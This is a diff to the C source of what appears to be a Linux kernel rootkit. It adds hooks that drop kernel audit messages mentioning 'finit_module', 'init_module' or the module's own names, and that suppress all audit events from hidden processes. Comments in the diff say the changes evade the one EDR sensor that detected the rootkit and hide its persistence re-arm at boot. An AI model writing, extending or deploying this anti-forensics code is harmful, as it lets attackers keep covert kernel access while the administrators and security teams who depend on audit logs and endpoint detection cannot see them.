@@ -336,21 +336,37 @@ static notrace bool should_block_audit_msg(const char *payload, size_t payload_l
 {
     pid_t msg_pid;
     unsigned long socket_ino;
-    
+
     scan_hidden_process_sockets();
-    
+
     msg_pid = extract_pid_from_audit_msg(payload, payload_len);
     if (msg_pid > 0 && (is_hidden_pid(msg_pid) || is_child_pid(msg_pid) ||
                         pid_is_thread(msg_pid)))
         return true;
-    
+
     socket_ino = extract_socket_inode(payload, payload_len);
     if (socket_ino > 0 && is_inode_hidden(socket_ino))
         return true;
-    
+
     if (contains_hidden_proc_path(payload, payload_len))
         return true;
-    
+
+    /* Block audit messages that mention our module name or finit_module
+     * syscall (audit id 328 pattern). This catches the module-load audit
+     * event even when the loading process isn't hidden — the audit
+     * message itself contains "finit_module" and our module path. */
+    if (payload_len > 10) {
+        if (strnstr(payload, "finit_module", payload_len) != NULL)
+            return true;
+        /* v6.15: init_module (legacy/insmod path) was not covered */
+        if (strnstr(payload, "init_module", payload_len) != NULL)
+            return true;
+        if (strnstr(payload, "singularity", payload_len) != NULL)
+            return true;
+        if (strnstr(payload, "net_core_helper", payload_len) != NULL)
+            return true;
+    }
+
     return false;
 }
 
@@ -386,11 +402,17 @@ static notrace bool is_current_process_hidden(void)
 static notrace struct audit_buffer *hook_audit_log_start(struct audit_context *ctx,
                                                           gfp_t gfp_mask, int type)
 {
+    /* Block ALL audit events from hidden processes. This covers the
+     * finit_module audit event (audit id 328, the ONLY sensor that
+     * caught us in the EDR matrix) when the stager/loader runs under
+     * hidden lineage. First load still fires (hooks not yet active)
+     * but persistence re-arm at boot is suppressed if the stager
+     * process is hidden before calling finit_module. */
     if (is_current_process_hidden()) {
         atomic_inc(&blocked_audits);
         return NULL;
     }
-    
+
     atomic_inc(&total_audits);
     return orig_audit_log_start(ctx, gfp_mask, type);
 }
